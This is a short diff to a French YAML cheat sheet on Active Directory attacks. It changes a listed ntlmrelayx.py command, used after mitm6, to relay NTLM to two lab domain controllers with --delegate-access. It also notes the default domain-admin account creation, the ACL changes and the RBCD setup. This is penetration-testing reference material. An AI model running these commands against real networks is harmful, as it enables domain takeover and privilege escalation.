@@ -38,4 +38,4 @@ sections:
   - titre: Outils
     points:
       - "`mitm6 -d domaine.lab`"
-      - "`ntlmrelayx.py -6 -t ldaps://dc01.domaine.lab -wh wpad.domaine.lab`"
+      - "`ntlmrelayx.py -6 -t ldaps://dc01.domaine.lab,ldaps://dc02.domaine.lab -wh wpad.domaine.lab --delegate-access` — un DC par relais ; par défaut ntlmrelayx crée un compte admin du domaine et pose des ACL (`--no-da --no-acl` pour s'en priver), `--delegate-access` pose un RBCD sur chaque machine relayée (fiche RBCD)."
